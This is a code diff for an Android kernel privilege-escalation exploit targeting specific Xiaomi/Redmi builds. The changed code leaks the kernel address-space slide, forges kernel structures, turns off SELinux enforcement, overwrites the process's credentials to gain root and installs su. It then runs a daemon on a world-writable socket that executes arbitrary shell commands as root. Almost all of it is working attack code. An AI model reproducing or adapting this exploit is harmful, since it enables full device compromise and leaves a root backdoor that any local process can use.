@@ -1,4 +1,9 @@
-// root198 v5: in-process root daemon (no exec), parent parked.
+// 209 universal (pearl 209 A14/A15 + Redmi K50 Pro 209 / matisse)
+// - tries hardware SAMPLE_IP KASLR slide leak first; when it succeeds all
+//   kernel addresses use the slid image mapping (works regardless of the
+//   platform's physical kernel load offset, e.g. Qualcomm/MTK differences)
+// - if the hw leak fails, falls back to the original pearl 209 route:
+//   linear-map alias (PAGE_OFFSET + image offset) + tracepoint slide leak
 #include "common.h"
 #include "kprobe_leak.h"
 
@@ -6,13 +11,38 @@
 #include <sys/socket.h>
 #include <sys/stat.h>
 #include <sys/un.h>
+#include <sys/utsname.h>
 #include <sys/wait.h>
 
 #define SOCK_PATH "/data/local/tmp/.root.sock"
 
+static void log_env(void)
+{
+    char buf[256];
+    int fd;
+    ssize_t n;
+    struct utsname u;
+
+    if (uname(&u) == 0)
+        printf("[env] kernel=%s machine=%s uid=%d euid=%d\n",
+               u.release, u.machine, getuid(), geteuid());
+    fd = open("/proc/sys/kernel/perf_event_paranoid", O_RDONLY);
+    if (fd >= 0) {
+        n = read(fd, buf, sizeof(buf) - 1);
+        close(fd);
+        if (n > 0) { buf[n] = 0; printf("[env] perf_event_paranoid=%s", buf); }
+    }
+    fd = open("/sys/fs/selinux/enforce", O_RDONLY);
+    if (fd >= 0) {
+        n = read(fd, buf, sizeof(buf) - 1);
+        close(fd);
+        if (n > 0) { buf[n] = 0; printf("[env] selinux_enforce=%s", buf); }
+    }
+}
+
 static void log_open(void)
 {
-    int fd = open("/data/local/tmp/r209.log",
+    int fd = open("/data/local/tmp/r209m.log",
                   O_WRONLY | O_CREAT | O_TRUNC | O_SYNC, 0666);
     if (fd >= 0) {
         dup2(fd, 1);
@@ -20,7 +50,6 @@ static void log_open(void)
         if (fd > 2) close(fd);
     }
 }
-
 
 static void dump_zp(const char *tag)
 {
@@ -51,7 +80,6 @@ static void serve_root(void)
     chmod(SOCK_PATH, 0777);
     if (listen(s, 8) != 0) { perror("listen"); _exit(3); }
 
-    /* install su into adbd's PATH before serving */
     {
         pid_t ip = fork();
         if (ip == 0) {
@@ -80,11 +108,6 @@ static void serve_root(void)
             _exit(4);
         }
         n = read(c, cmd, sizeof(cmd) - 1);
-        {
-            int dbg = open("/data/local/tmp/rootd_dbg.log",
-                           O_WRONLY | O_CREAT | O_APPEND | O_SYNC, 0666);
-            if (dbg >= 0) { dprintf(dbg, "accept=%d read=%zd\n", c, n); close(dbg); }
-        }
         if (n <= 0) { close(c); continue; }
         cmd[n] = 0;
         {
@@ -95,20 +118,9 @@ static void serve_root(void)
         if (p == 0) {
             dup2(c, 0); dup2(c, 1); dup2(c, 2);
             execl("/system/bin/sh", "sh", "-c", cmd, (char *)NULL);
-            {
-                int dbg = open("/data/local/tmp/rootd_dbg.log",
-                               O_WRONLY | O_CREAT | O_APPEND | O_SYNC, 0666);
-                if (dbg >= 0) { dprintf(dbg, "exec errno=%d\n", errno); close(dbg); }
-            }
             _exit(127);
         }
-        {
-            int dbg = open("/data/local/tmp/rootd_dbg.log",
-                           O_WRONLY | O_CREAT | O_APPEND | O_SYNC, 0666);
-            if (dbg >= 0) { dprintf(dbg, "fork=%d errno=%d\n", p, errno); close(dbg); }
-        }
         close(c);
-        /* do not wait: a slow/hung command must not block other clients */
         (void)p;
     }
 }
@@ -121,10 +133,11 @@ int main(void)
     const struct gl_runtime_ids *ids;
     uint64_t init_cred;
     pid_t child;
-    int rc;
+    int rc, got_hw = 0, attempt;
 
     log_open();
     setvbuf(stdout, NULL, _IONBF, 0);
+    log_env();
 
     if (!off) { puts("no profile"); return 1; }
 
@@ -142,18 +155,63 @@ int main(void)
     if (gl_trigger_run() != 0) { puts("[-] trigger failed"); return 2; }
     puts("[+] trigger ok"); dump_zp("after-trigger");
 
+    printf("[*] step hw slide leak\n");
+    for (attempt = 1; attempt <= 4; attempt++) {
+        errno = 0;
+        printf("[*] slide leak attempt %d/4\n", attempt);
+        if (gl_leak_slide_ip(off, &slide) == 0) { got_hw = 1; break; }
+        printf("[-] attempt %d failed errno=%d (%s)\n",
+               attempt, errno, strerror(errno));
+    }
+
+    if (got_hw) {
+        printf("[+] slide=%#llx (virtual image mapping)\n",
+               (unsigned long long)slide);
+        g_kimage_slide = slide;
+        g_use_virtual = 1;
+        g_scratch_lo = gl_alias_of_image(off->sym_init_task);
+        g_init_area = g_scratch_lo;
+        g_fake_lock = gl_alias_of_image(off->sym_panic_buf) +
+                      gl_fake_lock_region_offset();
+        /* 209: panic.buf block byte2=0x98 (even) would clear selinux_state
+         * initialized bit -> use __log_buf 0xffffffc00a9b0000 (byte2=0x9b) */
+        g_selinux_value = gl_alias_of_image(0xffffffc00a9b0000ULL);
+        printf("[*] virtual scratch=%#llx fake_lock=%#llx selinux_value=%#llx\n",
+               (unsigned long long)g_scratch_lo,
+               (unsigned long long)g_fake_lock,
+               (unsigned long long)g_selinux_value);
+    } else {
+        printf("[-] hw slide leak failed, fallback to linear alias path\n");
+        g_use_virtual = 0;
+        g_kimage_slide = 0;
+        g_selinux_value = 0;
+        g_scratch_lo = gl_alias_of_image(off->sym_init_task);
+        g_init_area = g_scratch_lo;
+        g_fake_lock = gl_alias_of_image(off->sym_panic_buf) +
+                      gl_fake_lock_region_offset();
+        printf("[*] linear scratch=%#llx fake_lock=%#llx\n",
+               (unsigned long long)g_scratch_lo,
+               (unsigned long long)g_fake_lock);
+    }
+
     printf("[*] step selinux write\n");
     if (gl_selinux_route(off) != 0) { puts("[-] selinux write failed"); return 3; }
     puts("[+] selinux enforcing=0"); dump_zp("after-selinux");
 
-    printf("[*] step perf open\n");
-    if (gl_perf_open(&perf, off, (pid_t)gl_get_tid()) != 0) {
-        puts("[-] perf open failed"); return 4;
+    if (!got_hw) {
+        printf("[*] step tracepoint slide\n");
+        if (gl_perf_open(&perf, off, (pid_t)gl_get_tid()) != 0) {
+            puts("[-] perf open failed");
+            return 4;
+        }
+        if (gl_leak_slide(&perf, &slide) != 0) {
+            puts("[-] tracepoint slide failed");
+            return 5;
+        }
+        gl_perf_close(&perf);
+        printf("[+] slide=%#llx (linear alias path)\n",
+               (unsigned long long)slide);
     }
-    printf("[*] step slide\n");
-    if (gl_leak_slide(&perf, &slide) != 0) { puts("[-] slide failed"); return 5; }
-    gl_perf_close(&perf);
-    printf("[+] slide=%#llx\n", (unsigned long long)slide);
 
     printf("[*] step task leak\n");
     if (gl_leak_task(&brk, slide) != 0) { puts("[-] task leak failed"); return 6; }
@@ -175,8 +233,6 @@ int main(void)
     if (rc != 0) { puts("[-] real_cred write failed"); return 9; }
     dump_zp("after-realcred");
 
-    /* with the fake lock in panic.buf, this repair does NOT dirty any
-     * user-visible page: it zeroes the stray 8 bytes at empty_zero_page+0 */
     printf("[*] step repair empty_zero_page[0]\n");
     rc = gl_write8(gl_alias_of_image(off->sym_zero_page), 0);
     printf("[*] repair rc=%d errno=%d\n", rc, errno);
@@ -203,8 +259,6 @@ int main(void)
         _exit(1);
     }
     printf("[+] server pid=%d (supervised)\n", child);
-    /* Parent stays alive (keeps the stale PI state referenced) and
-     * respawns the root daemon if it gets killed. */
     for (;;) {
         int st;
         pid_t r;
